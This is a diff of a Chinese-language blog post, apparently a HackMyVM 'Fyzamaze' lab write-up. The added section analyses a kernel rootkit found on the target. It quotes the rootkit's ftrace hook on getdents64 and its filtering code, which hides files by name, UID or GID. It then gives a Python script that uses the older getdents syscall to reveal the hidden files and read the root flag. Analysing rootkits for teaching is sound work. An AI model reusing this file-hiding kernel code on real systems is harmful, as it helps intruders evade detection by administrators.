@@ -1,7 +1,9 @@
 +++
 date = '2026-12-18T18:01:18+08:00'
-draft = true
+draft = false
 title = '[HMV]Fyzamaze渗透记录'
+tags = ['渗透','HackMyVM','HTTP2','Rootkit']
+categories = ["靶机渗透"]
 +++
 
 ![](https://hackmyvm.eu/static/images/vm/fyzamaze.png)
@@ -363,3 +365,305 @@ GET OUT OF MY HOUSE
 这里也没有flag  
 
 ### RootKit绕过
+
+查看/mnt目录, 发现目录为空, 而硬链接数量却为3, 这说明该目录中理论上应该还存在一个目录, 但我们现在看不到
+
+```shell
+root@amaze:/mnt# ls -laih
+total 8.0K
+522241 drwxr-xr-x  3 root root 4.0K Oct 24 21:01 .
+     2 drwxr-xr-x 18 root root 4.0K Dec  8 13:21 ..
+```
+
+查看系统运行的服务, 发现可疑服务`caraxes`
+
+```shell
+root@amaze:/mnt# ls -la /etc/systemd/system
+total 92
+drwxr-xr-x 19 root root 4096 Oct 24 22:19 .
+drwxr-xr-x  5 root root 4096 Oct 23 09:44 ..
+-rw-rw-r--  1 root root  223 Oct 24 02:41 caraxes.service
+-rw-rw-r--  1 root root  215 Oct 24 21:01 caraxes-watchdog.service
+lrwxrwxrwx  1 root root   46 Oct 24 08:01 dbus-fi.w1.wpa_supplicant1.service -> /usr/lib/systemd/system/wpa_supplicant.service
+lrwxrwxrwx  1 root root   44 Oct 24 08:03 dbus-org.freedesktop.ModemManager1.service -> /usr/lib/systemd/system/ModemManager.service
+lrwxrwxrwx  1 root root   57 Oct 24 08:01 dbus-org.freedesktop.nm-dispatcher.service -> /usr/lib/systemd/system/NetworkManager-dispatcher.service
+lrwxrwxrwx  1 root root   49 Oct 23 09:44 dbus-org.freedesktop.timesync1.service -> /usr/lib/systemd/system/systemd-timesyncd.service
+drwxr-xr-x  2 root root 4096 Oct 23 09:44 default.target.wants
+drwxr-xr-x  2 root root 4096 Oct 23 09:39 getty.target.wants
+drwxr-xr-x  2 root root 4096 Oct 24 08:01 graphical.target.wants
+drwxr-xr-x  2 root root 4096 Oct 23 09:44 hibernate.target.wants
+drwxr-xr-x  2 root root 4096 Oct 23 09:44 hybrid-sleep.target.wants
+lrwxrwxrwx  1 root root    9 Oct 24 08:21 ModemManager -> /dev/null
+drwxr-xr-x  2 root root 4096 Oct 24 22:18 multi-user.target.wants
+drwxr-xr-x  2 root root 4096 Oct 24 08:01 network-online.target.wants
+drwxr-xr-x  2 root root 4096 Oct 23 09:46 open-vm-tools.service.requires
+drwxr-xr-x  2 root root 4096 Oct 24 08:03 sockets.target.wants
+lrwxrwxrwx  1 root root   35 Oct 23 09:44 sshd.service -> /usr/lib/systemd/system/ssh.service
+drwxr-xr-x  2 root root 4096 Oct 23 09:44 sshd.service.wants
+drwxr-xr-x  2 root root 4096 Oct 23 09:44 sshd@.service.wants
+drwxr-xr-x  2 root root 4096 Oct 23 09:44 ssh.service.wants
+drwxr-xr-x  2 root root 4096 Oct 23 09:44 ssh.socket.wants
+drwxr-xr-x  2 root root 4096 Oct 23 09:44 suspend.target.wants
+drwxr-xr-x  2 root root 4096 Oct 23 09:44 suspend-then-hibernate.target.wants
+drwxr-xr-x  2 root root 4096 Oct 23 09:44 sysinit.target.wants
+drwxr-xr-x  2 root root 4096 Oct 23 10:00 timers.target.wants
+-rw-rw-r--  1 root root  311 Oct 24 11:00 ttyd-sandbox.service
+lrwxrwxrwx  1 root root   45 Oct 23 09:46 vmtoolsd.service -> /usr/lib/systemd/system/open-vm-tools.service
+-rw-rw-r--  1 root root  279 Oct 24 03:06 werkzeug-backend.service
+```
+
+查看它, ExecStart=/sbin/insmod /mnt/caraxes/caraxes.ko代表系统在启动时会加载caraxes.ko这个模块到系统内核, 但刚刚我们并没有看到它
+
+```shell
+root@amaze:/mnt# cat /etc/systemd/system/caraxes.service 
+[Unit]
+Description=Load Caraxes rootkit module
+After=local-fs.target
+Before=multi-user.target
+
+[Service]
+Type=oneshot
+ExecStart=/sbin/insmod /mnt/caraxes/caraxes.ko
+RemainAfterExit=yes
+
+[Install]
+WantedBy=multi-user.target
+```
+
+进入caraxes目录并列出内容
+
+```shell
+root@amaze:/mnt# cd caraxes
+root@amaze:/mnt/caraxes# ls -lah
+total 196K
+drwxrwxr-x 3 root root 4.0K Oct 24 00:10 .
+drwxr-xr-x 3 root root 4.0K Oct 24 21:01 ..
+-rw-rw-r-- 1 root root 5.8K Oct 23 23:53 ftrace_helper.h
+drwxrwxr-x 8 root root 4.0K Oct 23 23:53 .git
+-rw-rw-r-- 1 root root  448 Oct 23 23:53 .gitignore
+-rw-rw-r-- 1 root root 3.0K Oct 23 23:53 hooks_filldir.h
+-rw-rw-r-- 1 root root 3.1K Oct 23 23:53 hooks_getdents64.h
+-rw-rw-r-- 1 root root  560 Oct 23 23:53 hooks.h
+-rw-rw-r-- 1 root root  35K Oct 23 23:53 LICENSE
+-rw-rw-r-- 1 root root  184 Oct 23 23:53 Makefile
+-rw-rw-r-- 1 root root  13K Oct 24 00:10 .module-common.o
+-rw-rw-r-- 1 root root  70K Oct 24 00:10 ..module-common.o.cmd
+-rw-rw-r-- 1 root root   23 Oct 24 00:10 modules.order
+-rw-rw-r-- 1 root root  106 Oct 24 00:10 .modules.order.cmd
+-rw-rw-r-- 1 root root    0 Oct 24 00:10 Module.symvers
+-rw-rw-r-- 1 root root  156 Oct 24 00:10 .Module.symvers.cmd
+-rw-rw-r-- 1 root root 6.2K Oct 23 23:53 README.md
+-rw-rw-r-- 1 root root 1.5K Oct 24 00:08 rootkit.h
+-rw-rw-r-- 1 root root 5.1K Oct 23 23:53 stdlib.h
+```
+
+查看hooks.h
+
+```h
+#pragma once
+
+#include "ftrace_helper.h"
+
+#include "hooks_getdents64.h"
+//#include "hooks_filldir.h"
+
+static struct ftrace_hook syscall_hooks[] = {
+        HOOK("sys_getdents64", hook_sys_getdents64, &orig_sys_getdents64),
+        //HOOK_NOSYS("fillonedir", hook_fillonedir, &orig_fillonedir),
+        //HOOK_NOSYS("filldir", hook_filldir, &orig_filldir),
+        //HOOK_NOSYS("filldir64", hook_filldir64, &orig_filldir64),
+        //HOOK_NOSYS("compat_fillonedir", hook_compat_fillonedir, &orig_compat_fillonedir),
+        //HOOK_NOSYS("compat_filldir", hook_compat_filldir, &orig_compat_filldir),
+};
+```
+
+根据结构体名`ftrace_hook`可知该hook使用了`ftrace`来跟踪或拦截内核函数  
+`sys_getdents64`: 要拦截的函数名, `getdents64` 是读取目录项的系统调用，用户态 ls、readdir 等最终会走到它。rootkit 通过 hook 它来过滤目录项，从而隐藏文件。  
+`hook_sys_getdents64`：自定义的替换函数。当内核调用 sys_getdents64 时，实际会跳到这个函数
+
+查看hooks_getdent64.h, 找到`hook_sys_getdents64`的函数定义:
+
+```h
+static asmlinkage int hook_sys_getdents64(unsigned int fd, struct linux_dirent __user *dirent, unsigned int count) {
+        int res;
+
+        res = orig_sys_getdents64(regs);
+
+
+        if (res <= 0){
+                // The original getdents failed - we aint mangling with that.
+                return res;
+        }
+
+        res = evil(dirent, res, fd);
+
+        return res;
+}
+```
+
+发现它将原始的getdents64的结果用`evil`函数处理了, 向上翻可找到`evil`函数的定义:
+
+```h
+int __always_inline evil(struct linux_dirent __user * dirent, int res, int fd) {
+        int err;
+        unsigned long off = 0;
+        struct kstat *stat = kzalloc(sizeof(struct kstat), GFP_KERNEL);
+        int user;
+        int group;
+        struct linux_dirent64 *dir, *kdir, *kdirent, *prev = NULL;
+
+        kdirent = kzalloc(res, GFP_KERNEL);
+        if (kdirent == NULL){
+                //printk(KERN_DEBUG "kzalloc failed\n");
+                return res;
+        }
+
+        err = copy_from_user(kdirent, dirent, res);
+        if (err){
+                //printk(KERN_DEBUG "can not copy from user!\n");
+                goto out;
+        }
+
+        int (*vfs_fstatat_ptr)(int, const char __user *, struct kstat *, int) = (int (*)(int, const char __user *, struct kstat *, int))lookup_name("vfs_fstatat");
+
+        //printk(KERN_DEBUG "vfs_fstatat_ptr is at %lx\n", vfs_fstatat_ptr);
+
+        while (off < res) {
+                kdir = (void *)kdirent + off;
+                dir = (void *)dirent + off;
+                err = vfs_fstatat_ptr(fd, dir->d_name, stat, 0);
+                if (err){
+                        //printk(KERN_DEBUG "can not read file attributes!\n");
+                        goto out;
+                }
+                user = (int)stat->uid.val;
+                group = (int)stat->gid.val;
+                if (strstr(kdir->d_name, MAGIC_WORD)
+                        || user == USER_HIDE
+                        || group == GROUP_HIDE) {
+                        if (kdir == kdirent) {
+                                res -= kdir->d_reclen;
+                                memmove(kdir, (void *)kdir + kdir->d_reclen, res);
+                                continue;
+                        }
+                        prev->d_reclen += kdir->d_reclen;
+                } else {
+                        prev = kdir;
+                }
+                off += kdir->d_reclen;
+        }
+        err = copy_to_user(dirent, kdirent, res);
+        if (err){
+                //printk(KERN_DEBUG "can not copy back to user!\n");
+                goto out;
+        }
+        out:
+                kfree(stat);
+                kfree(kdirent);
+        return res;
+}
+```
+
+注意到隐藏条件
+
+```h
+if (strstr(kdir->d_name, MAGIC_WORD)
+                        || user == USER_HIDE
+                        || group == GROUP_HIDE) {
+                            .............
+                }
+```
+
+只要满足以下任意一个条件，文件或目录就会被隐藏：
+
+1. 名称包含指定的关键词。
+2. 文件属主 UID 是指定值。
+3. 文件属组 GID 是指定值。
+
+查看rootkit.h
+
+```h
+char* MAGIC_WORD = "caraxes";            
+int USER_HIDE = 1001; // second user on a system                                   
+int GROUP_HIDE = 21; // group: fax
+```
+
+现在我们知道这个rootkit会隐藏符合任意以下条件的文件
+
+1. 文件名包含caraxes
+2. 文件属组UID为1001
+3. 文件属组GID为21
+
+由于只hook了`getdents64`, 而没有hook旧版的`getdents`, 所以我们可以用旧函数来绕过  
+使用python编写绕过脚本, 这里参考了[这篇WriteUp](https://sp1ke-sec.github.io/p/hmv-fyzamaze)
+
+```python
+#!/usr/bin/python3
+import os, stat, sys, ctypes, struct
+
+libc = ctypes.CDLL(None, use_errno=True)    # ctypes.CDLL(None) 加载当前进程的 libc，用于直接调用
+SYS_getdents = 78
+
+def listdir(path):
+    # 只读+目录方式打开目录
+    # O_RDONLY限制只读, O_DIRECTORY限制目标必须是目录, |按位或, 将两个标志合并
+    fd = os.open(path, os.O_RDONLY | os.O_DIRECTORY)
+    names = []
+    try:
+        size = 65536
+        buf = ctypes.create_string_buffer(size) # 创建一个64kb的字符缓冲区
+        while True:
+            n = libc.syscall(
+                ctypes.c_long(SYS_getdents),    # 系统调用号
+                ctypes.c_int(fd),               # 目录文件描述符
+                ctypes.byref(buf),              # byref取缓冲区指针
+                ctypes.c_int(size)              # 缓冲区大小
+                )                       # 返回实际写入的字节数, c_long类型
+            n = ctypes.c_long(n).value  # 将c_long类型数据转换回python的int
+            if n <= 0:
+                break
+            data = buf.raw[:n]  # 只取前 n 字节，也就是内核实际写入的目录项数据
+            off = 0
+            while off + 18 <= n:
+                # < 小端序
+                # Q: 无符号64位整数, 对应d_info(inode号)和d_off(目录项偏移)
+                # H: 无符号16位整数, 对应d_reclen(记录长度, 这个目录项在缓冲区中占用的总字节数)
+                d_ino, d_off, d_reclen = struct.unpack_from("<QQH", data, off)
+                if d_reclen < 18 or off + d_reclen > n:
+                    break
+                # d_name在d_reclen之后, \x00结束
+                nm = data[off+18: off + d_reclen].split(b"\x00", 1)[0]
+                try:
+                    nm = nm.decode("utf-8", "surrogateescape")  # surrogateescape 容忍非 UTF-8 字节
+                except Exception:
+                    nm = repr(nm)
+                if nm not in (".", ".."):
+                    names.append(nm)
+                off += d_reclen
+    finally:
+        os.close(fd)
+    return names
+
+if __name__ == "__main__":
+    path = sys.argv[1]
+    names = listdir(path)
+    for name in names:
+        full = os.path.join(path, name)
+        st = os.lstat(full)
+        kind = 'd' if stat.S_ISDIR(st.st_mode) else ('l' if stat.S_ISLNK(st.st_mode) else 'f')
+        print(f"{kind} {st.st_uid}:{st.st_gid} {st.st_size:>8} {full}", flush=True)
+```
+
+运行后发现root_caraxes.txt
+
+```shell
+root@amaze:/tmp# python3 getdents.py /mnt
+f 0:0       71 /mnt/root_caraxes.txt
+d 0:0     4096 /mnt/caraxes
+```
+
+读取获得rootflag
+
+```text
+ROOT{b915889cdd3a0d6dc360b0df2540ee83a5a500008f7fab2d6825ad60e5362440}
+```
